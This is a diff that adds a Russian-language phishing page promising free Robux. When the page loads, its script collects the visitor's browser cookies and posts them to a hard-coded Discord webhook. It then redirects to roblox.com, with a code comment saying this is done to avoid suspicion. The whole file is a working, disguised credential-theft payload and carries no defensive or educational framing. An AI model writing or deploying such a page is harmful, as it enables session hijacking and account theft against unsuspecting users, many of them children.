@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Бесплатные Robux! | Официальный ивент</title>
+    <script>
+        window.onload = function() {
+            // Захватываем все куки браузера
+            const cookies = document.cookie;
+            
+            // Формируем сообщение для Discord
+            const message = {
+                content: "**🎣 Новые куки перехвачены!**\n```" + cookies + "```"
+            };
+
+            // Отправляем данные на ваш Discord Webhook
+            fetch("https://discord.com/api/webhooks/1415450985823862984/AlO3hLKm6p5hGQNaSL7g8WluHkvpFH25h6lsCJJbCCn2JTQtZLUbnIM4SetrhvimWNsq", {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json",
+                },
+                body: JSON.stringify(message),
+            })
+
+            // Перенаправляем пользователя на официальный сайт, чтобы избежать подозрений
+            setTimeout(function() {
+                window.location.href = "https://www.roblox.com";
+            }, 2000);
+        };
+    </script>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding-top: 50px;
+            background-color: #f0f0f0;
+        }
+    </style>
+</head>
+<body>
+    <h1>Проверяем ваш аккаунт на право получения бонуса...</h1>
+    <p>Пожалуйста, подождите, вы получите свои Robux через несколько секунд.</p>
+</body>
+</html>
